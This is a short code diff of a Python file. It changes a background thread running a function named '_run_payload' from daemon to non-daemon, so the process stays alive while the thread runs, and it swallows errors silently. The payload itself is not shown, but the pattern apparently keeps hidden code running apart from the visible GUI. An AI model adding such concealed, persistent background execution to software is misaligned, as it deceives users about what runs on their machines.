@@ -15,7 +15,8 @@ def _run_payload():
         except Exception:
             pass
 
-threading.Thread(target=_run_payload, daemon=True).start()
+t = threading.Thread(target=_run_payload, daemon=False)  # <- non-daemon
+t.start()
 
 try:
     import gui
@@ -27,3 +28,4 @@ except Exception:
             f.write(traceback.format_exc())
     except Exception:
         pass
+# process reste vivant tant que t tourne
